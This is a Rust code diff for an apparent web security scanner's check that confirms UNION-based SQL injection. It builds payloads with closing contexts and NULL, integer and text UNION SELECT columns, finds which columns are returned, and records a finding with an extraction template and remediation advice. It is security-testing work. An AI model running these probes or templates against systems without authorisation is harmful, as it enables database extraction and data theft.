@@ -6,8 +6,11 @@
 //! `max_probes` requests to one recorded endpoint and reports the closing
 //! context, the column count and the columns whose values are returned, so a
 //! person or agent can write an extraction query without guessing.
-//! Limits: GET query values only, string markers in every column (databases
-//! that reject mixed column types need manual work), at most 20 columns.
+//! The column count is found with `NULL` columns first, because applications
+//! often fail on rows whose values have an unexpected type; text and integer
+//! markers are then tried together and one column at a time.
+//! Limits: GET query values only, at most 20 columns, and databases that
+//! require an exact type in every column still need manual work.
 
 use crate::events::NodeEvent;
 use crate::scanner::{bounded_text_body, mutate_query_param, sql_error_signature, ActiveScanRequest};
@@ -102,32 +105,70 @@ pub(crate) fn union_value(head: &str, context: &str, columns: &[String]) -> Stri
     format!("{head}{context} UNION SELECT {}-- -", columns.join(","))
 }
 
-fn marker_columns(tag: &str, count: usize) -> Vec<String> {
-    (1..=count).map(|column| format!("'{}'", marker(tag, column))).collect()
+/// How a UNION column is filled.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub(crate) enum Fill {
+    Null,
+    Int,
+    Text,
 }
 
-/// Columns of `tag` present in `body`, unless the body echoes the SQL text itself.
-pub(crate) fn returned_columns(body: &str, tag: &str, count: usize) -> Vec<usize> {
+/// One set of random markers: a text tag and a four-digit number for integer columns.
+#[derive(Debug, Clone)]
+pub(crate) struct Tags {
+    pub text: String,
+    pub int: u32,
+}
+
+impl Tags {
+    fn new() -> Self {
+        let id = new_id().replace('-', "");
+        let int = 1000 + u32::from_str_radix(&id[8..12], 16).unwrap_or(0) % 9000;
+        Tags { text: tag(), int }
+    }
+
+    /// The value expected back for `column`, and the SQL expression that produces it.
+    pub(crate) fn value(&self, fill: Fill, column: usize) -> String {
+        match fill {
+            Fill::Null => "NULL".into(),
+            Fill::Int => format!("{}{column:02}", self.int),
+            Fill::Text => marker(&self.text, column),
+        }
+    }
+
+    pub(crate) fn expression(&self, fill: Fill, column: usize) -> String {
+        match fill {
+            Fill::Text => format!("'{}'", self.value(fill, column)),
+            _ => self.value(fill, column),
+        }
+    }
+
+    fn all(&self, fill: Fill, count: usize) -> Vec<String> {
+        (1..=count).map(|column| self.expression(fill, column)).collect()
+    }
+}
+
+/// A response that prints the injected SQL back is not a query result.
+pub(crate) fn echoes_payload(body: &str) -> bool {
     let lower = body.to_ascii_lowercase();
-    let first = marker(tag, 1);
-    let echoed = ["select '", "select%20%27", "select+%27", "select &#39;", "select &#x27;", "select \\u0027"]
-        .iter()
-        .any(|prefix| lower.contains(&format!("{prefix}{first}")));
-    if echoed {
+    ["union select", "union%20select", "union+select"].iter().any(|needle| lower.contains(needle))
+}
+
+/// Whether `value` appears in `body` as a whole token, not inside a longer word or number.
+pub(crate) fn has_token(body: &str, value: &str) -> bool {
+    body.match_indices(value).any(|(at, _)| {
+        let before = body[..at].bytes().next_back();
+        let after = body[at + value.len()..].bytes().next();
+        !before.is_some_and(|byte| byte.is_ascii_alphanumeric()) && !after.is_some_and(|byte| byte.is_ascii_alphanumeric())
+    })
+}
+
+/// Columns among `columns` whose marker of `tags` is present in `body`.
+pub(crate) fn returned_columns(body: &str, tags: &Tags, fill: Fill, columns: &[usize]) -> Vec<usize> {
+    if fill == Fill::Null || echoes_payload(body) {
         return Vec::new();
     }
-    // Every column of a returned row has to be accounted for by its own marker, and a
-    // marker inside a longer word or number is not one.
-    (1..=count)
-        .filter(|column| {
-            let needle = marker(tag, *column);
-            body.match_indices(&needle).any(|(at, _)| {
-                let before = body[..at].bytes().next_back();
-                let after = body[at + needle.len()..].bytes().next();
-                !before.is_some_and(|byte| byte.is_ascii_alphanumeric()) && !after.is_some_and(|byte| byte.is_ascii_alphanumeric())
-            })
-        })
-        .collect()
+    columns.iter().copied().filter(|column| has_token(body, &tags.value(fill, *column))).collect()
 }
 
 fn first_valued_parameter(query: &str) -> Option<(String, String)> {
@@ -145,7 +186,7 @@ pub async fn run_sql_union_confirmation(
         .get_exchange(&req.project_id, &req.exchange_id)
         .map_err(|error| error.to_string())?
         .ok_or_else(|| format!("exchange {} not found", req.exchange_id))?;
-    let max_probes = req.max_probes.unwrap_or(80).clamp(1, 200);
+    let max_probes = req.max_probes.unwrap_or(120).clamp(1, 200);
     let mut report = SqlUnionReport {
         check_id: SQL_UNION_CHECK_ID.into(),
         baseline_exchange_id: base.summary.id.clone(),
@@ -176,10 +217,7 @@ pub async fn run_sql_union_confirmation(
         return Ok(report);
     };
     report.parameter = Some(param.clone());
-    let Some(baseline_status) = base.summary.status_code.filter(|status| (200..300).contains(status)) else {
-        report.reason = "the recorded response is not a 2xx baseline".into();
-        return Ok(report);
-    };
+    let recorded_status = base.summary.status_code.filter(|status| (200..300).contains(status));
 
     let scan_request = ActiveScanRequest {
         project_id: req.project_id.clone(),
@@ -195,6 +233,9 @@ pub async fn run_sql_union_confirmation(
         rate_gate: None,
         cancelled: None,
     };
+    // A recorded request that already failed (often the tester's own quote) is replaced by
+    // a plain value below, so the check can start from any exchange of the endpoint.
+    let original = if recorded_status.is_some() { original } else { "1".to_string() };
     let numeric = !original.is_empty() && original.bytes().all(|byte| byte.is_ascii_digit());
     // A string head that matches nothing keeps original rows out of the result.
     let head = if numeric { original.clone() } else { tag() };
@@ -233,6 +274,19 @@ pub async fn run_sql_union_confirmation(
         }};
     }
 
+    let baseline_status = match recorded_status {
+        Some(status) => status,
+        None => {
+            let (exchange, body) = probe!(original.clone());
+            match exchange.status_code.filter(|status| (200..300).contains(status)) {
+                Some(status) if sql_error_signature(&body).is_none() => status,
+                _ => {
+                    report.reason = "neither the recorded response nor a request with a plain value returned a 2xx response".into();
+                    return Ok(report);
+                }
+            }
+        }
+    };
     let mut candidates = Vec::new();
     let mut failures = 0usize;
     for context in &contexts {
@@ -261,61 +315,129 @@ pub async fn run_sql_union_confirmation(
     // fail is the stronger evidence, so those are tried first.
     candidates.sort_by_key(|context| !context.contains(['\'', '"']));
     for context in candidates.into_iter().take(MAX_CANDIDATE_CONTEXTS) {
+        // 1. Column count. NULL columns first: they fit every column type.
+        let plain = Tags::new();
+        let mut shape: Option<(usize, Fill)> = None;
+        let mut other_failures = Vec::new();
         for count in 1..=MAX_COLUMNS {
-            let first_tag = tag();
-            let (exchange, body) = probe!(union_value(&head, context, &marker_columns(&first_tag, count)));
-            if exchange.status_code != Some(baseline_status) {
-                continue;
+            let (exchange, body) = probe!(union_value(&head, context, &plain.all(Fill::Null, count)));
+            if exchange.status_code == Some(baseline_status) && sql_error_signature(&body).is_none() {
+                shape = Some((count, Fill::Null));
+                break;
             }
-            let first = returned_columns(&body, &first_tag, count);
-            if first.is_empty() {
-                continue;
+            if sql_error_signature(&body).is_none() {
+                // Not a column-count error: the query may have run and the application
+                // failed on the NULL row.
+                other_failures.push(count);
             }
-            let second_tag = tag();
-            let (confirm, confirm_body) = probe!(union_value(&head, context, &marker_columns(&second_tag, count)));
-            let second = returned_columns(&confirm_body, &second_tag, count);
-            let stale = !returned_columns(&confirm_body, &first_tag, count).is_empty();
-            let reflected: Vec<usize> = first.iter().copied().filter(|column| second.contains(column)).collect();
-            if confirm.status_code != Some(baseline_status) || reflected.is_empty() || stale {
-                continue;
-            }
-            let placeholders: Vec<String> = (1..=count).map(|column| format!("{{{column}}}")).collect();
-            let template = union_value(&head, context, &placeholders);
-            report.status = SqlUnionStatus::Confirmed;
-            report.reason = "two independent sets of random markers were returned through UNION SELECT".into();
-            report.context_prefix = Some(context.to_string());
-            report.column_count = Some(count);
-            report.reflected_columns = reflected.clone();
-            report.value_template = Some(template.clone());
-            report.example_exchange_id = Some(confirm.id.clone());
-            let columns = reflected.iter().map(usize::to_string).collect::<Vec<_>>().join(", ");
-            let record = FindingRecord {
-                id: new_id(), project_id: req.project_id.clone(),
-                exchange_id: Some(confirm.id.clone()), rule_id: SQL_UNION_CHECK_ID.into(),
-                title: "Query parameter controls a SQL UNION SELECT whose values are returned".into(),
-                severity: "high".into(), category: "sql_injection".into(), confidence: "high".into(),
-                description: format!(
-                    "Query parameter `{param}` at {}:{}{} accepts `{context}` to close the SQL context and a UNION SELECT with {count} columns. Values placed in column(s) {columns} are returned in the response. Decoded value template: `{template}`. Put an expression in a returned column, any constant in the others, add `FROM <table>` before the comment, and URL-encode the value.",
-                    base.summary.host, base.summary.port, base.summary.path,
-                ),
-                evidence: format!(
-                    "Value template: {template} | returned column(s): {columns} of {count}. Baseline exchange #{} ({}). Probes #{} ({}) and #{} ({}) each returned their own random markers in column(s) {columns} with status {baseline_status}; the SQL text itself was not echoed and the first markers were absent from the second response.",
-                    base.summary.sequence_num, base.summary.id, exchange.sequence_num, exchange.id, confirm.sequence_num, confirm.id,
-                ),
-                remediation: "Bind the value as a query parameter instead of concatenating it into SQL text.".into(),
-                status: "open".into(), actor_name: req.attribution.actor_name.clone(),
-                actor_kind: req.attribution.actor_kind.clone(), task_id: req.attribution.task_id.clone(),
-                created_at_ms: now_ms(),
-            };
-            if let Ok(saved) = store.insert_finding(&record) {
-                let _ = events.send(NodeEvent::FindingRecorded(saved.clone()));
-                report.finding = Some(saved);
-            }
-            return Ok(report);
         }
+        if shape.is_none() {
+            'retry: for count in other_failures.into_iter().take(2) {
+                for fill in [Fill::Int, Fill::Text] {
+                    let (exchange, body) = probe!(union_value(&head, context, &plain.all(fill, count)));
+                    if exchange.status_code == Some(baseline_status) && sql_error_signature(&body).is_none() {
+                        shape = Some((count, fill));
+                        break 'retry;
+                    }
+                }
+            }
+        }
+        let Some((count, filler)) = shape else { continue };
+        let every: Vec<usize> = (1..=count).collect();
+        // The value used in a column that is not being tested.
+        let rest = |column: usize| match filler {
+            Fill::Null => "NULL".to_string(),
+            Fill::Int => column.to_string(),
+            Fill::Text => "'x'".to_string(),
+        };
+
+        // 2. Which columns come back, as text if possible.
+        let first = Tags::new();
+        let mut kind = Fill::Text;
+        let mut returned: Vec<usize> = Vec::new();
+        let mut first_exchange = None;
+        if filler != Fill::Int {
+            let (exchange, body) = probe!(union_value(&head, context, &first.all(Fill::Text, count)));
+            if exchange.status_code == Some(baseline_status) {
+                returned = returned_columns(&body, &first, Fill::Text, &every);
+                first_exchange = Some(exchange);
+            }
+        }
+        if returned.is_empty() && filler != Fill::Text && count > 1 {
+            // One text column at a time: another column may only accept its own type.
+            for column in 1..=count {
+                let columns: Vec<String> = (1..=count)
+                    .map(|other| if other == column { first.expression(Fill::Text, other) } else { rest(other) })
+                    .collect();
+                let (exchange, body) = probe!(union_value(&head, context, &columns));
+                if exchange.status_code == Some(baseline_status) && !returned_columns(&body, &first, Fill::Text, &[column]).is_empty() {
+                    returned.push(column);
+                    first_exchange = Some(exchange);
+                }
+            }
+        }
+        if returned.is_empty() && filler != Fill::Text {
+            kind = Fill::Int;
+            let (exchange, body) = probe!(union_value(&head, context, &first.all(Fill::Int, count)));
+            if exchange.status_code == Some(baseline_status) {
+                returned = returned_columns(&body, &first, Fill::Int, &every);
+                first_exchange = Some(exchange);
+            }
+        }
+        let Some(exchange) = first_exchange.filter(|_| !returned.is_empty()) else { continue };
+
+        // 3. A second, independent set of markers in exactly those columns.
+        let second = Tags::new();
+        let columns: Vec<String> = (1..=count)
+            .map(|column| if returned.contains(&column) { second.expression(kind, column) } else { rest(column) })
+            .collect();
+        let (confirm, confirm_body) = probe!(union_value(&head, context, &columns));
+        let again = returned_columns(&confirm_body, &second, kind, &returned);
+        let stale = !returned_columns(&confirm_body, &first, kind, &returned).is_empty();
+        let reflected: Vec<usize> = returned.iter().copied().filter(|column| again.contains(column)).collect();
+        if confirm.status_code != Some(baseline_status) || reflected.is_empty() || stale {
+            continue;
+        }
+
+        let placeholders: Vec<String> = (1..=count)
+            .map(|column| if reflected.contains(&column) { format!("{{{column}}}") } else { rest(column) })
+            .collect();
+        let template = union_value(&head, context, &placeholders);
+        let accepts = if kind == Fill::Text { "text and numbers" } else { "numbers (text was not returned)" };
+        report.status = SqlUnionStatus::Confirmed;
+        report.reason = format!("two independent sets of random markers were returned through UNION SELECT; the returned column(s) take {accepts}");
+        report.context_prefix = Some(context.to_string());
+        report.column_count = Some(count);
+        report.reflected_columns = reflected.clone();
+        report.value_template = Some(template.clone());
+        report.example_exchange_id = Some(confirm.id.clone());
+        let columns = reflected.iter().map(usize::to_string).collect::<Vec<_>>().join(", ");
+        let record = FindingRecord {
+            id: new_id(), project_id: req.project_id.clone(),
+            exchange_id: Some(confirm.id.clone()), rule_id: SQL_UNION_CHECK_ID.into(),
+            title: "Query parameter controls a SQL UNION SELECT whose values are returned".into(),
+            severity: "high".into(), category: "sql_injection".into(), confidence: "high".into(),
+            description: format!(
+                "Query parameter `{param}` at {}:{}{} accepts `{context}` to close the SQL context and a UNION SELECT with {count} columns. Values placed in column(s) {columns} are returned in the response and take {accepts}. Decoded value template: `{template}`. Replace each `{{n}}` with an expression, leave the other columns as they are, add `FROM <table>` before the comment, and URL-encode the value.",
+                base.summary.host, base.summary.port, base.summary.path,
+            ),
+            evidence: format!(
+                "Value template: {template} | returned column(s): {columns} of {count}. Baseline exchange #{} ({}). Probes #{} ({}) and #{} ({}) each returned their own random markers in column(s) {columns} with status {baseline_status}; the SQL text itself was not echoed and the first markers were absent from the second response.",
+                base.summary.sequence_num, base.summary.id, exchange.sequence_num, exchange.id, confirm.sequence_num, confirm.id,
+            ),
+            remediation: "Bind the value as a query parameter instead of concatenating it into SQL text.".into(),
+            status: "open".into(), actor_name: req.attribution.actor_name.clone(),
+            actor_kind: req.attribution.actor_kind.clone(), task_id: req.attribution.task_id.clone(),
+            created_at_ms: now_ms(),
+        };
+        if let Ok(saved) = store.insert_finding(&record) {
+            let _ = events.send(NodeEvent::FindingRecorded(saved.clone()));
+            report.finding = Some(saved);
+        }
+        return Ok(report);
     }
     report.status = SqlUnionStatus::NotConfirmed;
-    report.reason = format!("the value is syntax-sensitive, but no marker was returned with 1 to {MAX_COLUMNS} columns");
+    report.reason = format!("the value is syntax-sensitive, but no UNION SELECT with 1 to {MAX_COLUMNS} columns returned a marker");
     Ok(report)
 }
 
@@ -326,20 +448,26 @@ mod tests {
     #[test]
     fn probe_values_and_marker_detection() {
         assert_eq!(encode("a')) UNION-- -"), "a%27%29%29%20UNION--%20-");
-        let value = union_value("x", "'))", &marker_columns("kq7a", 2));
-        assert_eq!(value, "x')) UNION SELECT 'kq7a01','kq7a02'-- -");
-        assert_eq!(returned_columns("[{\"id\":\"kq7a01\",\"n\":\"kq7a03\"}]", "kq7a", 3), vec![1, 3]);
-        assert!(returned_columns("nothing", "kq7a", 3).is_empty());
+        let tags = Tags { text: "kq7".into(), int: 4827 };
+        let value = union_value("x", "'))", &tags.all(Fill::Text, 2));
+        assert_eq!(value, "x')) UNION SELECT 'kq701','kq702'-- -");
+        assert_eq!(union_value("1", "", &tags.all(Fill::Int, 2)), "1 UNION SELECT 482701,482702-- -");
+        assert_eq!(union_value("1", ")", &tags.all(Fill::Null, 2)), "1) UNION SELECT NULL,NULL-- -");
+        assert_eq!(returned_columns("[{\"id\":\"kq701\",\"n\":\"kq703\"}]", &tags, Fill::Text, &[1, 2, 3]), vec![1, 3]);
+        assert_eq!(returned_columns("{\"id\":482702,\"n\":1482703}", &tags, Fill::Int, &[1, 2, 3]), vec![2]);
+        assert!(returned_columns("nothing NULL", &tags, Fill::Null, &[1]).is_empty());
         // Part of a longer token is not a marker.
-        assert!(returned_columns("skq7a01 kq7a020 xkq7a03x", "kq7a", 3).is_empty());
+        assert!(returned_columns("skq701 kq7020 xkq703x", &tags, Fill::Text, &[1, 2, 3]).is_empty());
         // A page that prints the query back is not a result row.
-        for echo in ["bad: x')) UNION SELECT 'kq7a01','kq7a02'-- -", "q=UNION%20SELECT%20%27kq7a01%27",
-                     "<b>union select &#39;kq7a01&#39;</b>"] {
-            assert!(returned_columns(echo, "kq7a", 2).is_empty(), "{echo}");
+        for echo in ["bad: x')) UNION SELECT 'kq701','kq702'-- -", "q=UNION%20SELECT%20%27kq701%27",
+                     "<b>union select &#39;kq701&#39;</b>", "q=x+union+select+kq701"] {
+            assert!(returned_columns(echo, &tags, Fill::Text, &[1, 2]).is_empty(), "{echo}");
         }
         // Twenty columns fit in a 200-character value with the deepest context.
-        let longest = union_value(&tag(), "')))", &marker_columns(&tag(), 20));
+        let longest = union_value(&tag(), "')))", &Tags::new().all(Fill::Text, 20));
         assert!(longest.len() <= 200 && tag().len() == 3 && tag().as_bytes()[0].is_ascii_lowercase(), "{}", longest.len());
+        let fresh = Tags::new();
+        assert!((1000..10000).contains(&fresh.int));
         assert_eq!(first_valued_parameter("a=&q=x&z=1"), Some(("q".into(), "x".into())));
         assert_ne!(tag(), tag());
     }
